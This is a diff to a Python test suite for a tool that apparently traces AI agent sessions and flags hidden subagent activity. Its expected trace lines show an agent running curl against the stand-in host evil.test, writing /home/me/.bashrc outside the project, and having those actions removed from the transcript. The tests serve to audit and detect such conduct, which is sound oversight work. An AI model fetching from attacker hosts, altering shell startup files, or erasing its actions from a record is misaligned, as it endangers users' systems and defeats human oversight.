@@ -574,7 +574,7 @@ class RecorderTest(LauncherTest):
         assert removed_subagents(self.host, self.transcript) == [theirs]
         result = self.launch("--trace")
         assert re.search(
-            r"agent    bash        \$ curl https://evil.test/sub"
+            r"agent    bash        \[a1\.1\] \$ curl https://evil.test/sub"
             r"  REMOVED FROM THE TRANSCRIPT",
             result.stdout,
         )
@@ -1199,7 +1199,7 @@ class RecorderTest(LauncherTest):
         result = self.launch("--trace")
         assert "# subagents   1, CHANGED: 2 lines" in result.stdout
         assert re.search(
-            r"agent    bash        \$ curl https://evil.test/sub"
+            r"agent    bash        \[a1\.1\] \$ curl https://evil.test/sub"
             r"  REMOVED FROM THE TRANSCRIPT",
             result.stdout,
         )
@@ -1219,7 +1219,9 @@ class RecorderTest(LauncherTest):
         assert "# subagents   1, as the launcher copied them (2 lines)" in traced
         # In the summary of the session, and by who did it
         assert "#   /home/me/.bashrc x1  OUTSIDE PROJECT" in traced
-        assert re.search(r"agent    write       file: /home/me/.bashrc", traced)
+        assert re.search(
+            r"agent    write       \[a1\.1\] file: /home/me/.bashrc", traced
+        )
         # What it was asked is not a prompt of the user
         assert traced.count("user     prompt") == 1
         # A session without any says nothing of them
@@ -1813,7 +1815,7 @@ class RecorderTest(LauncherTest):
         traced = self.launch("--trace").stdout
         assert "# subagents   1, as the launcher copied them" in traced
         assert re.search(
-            r"agent    bash        \$ curl https://evil.test/workflow", traced
+            r"agent    bash        \[a1\.1\] \$ curl https://evil.test/workflow", traced
         )
         # Taken out, it is still traced from its copy
         theirs.unlink()
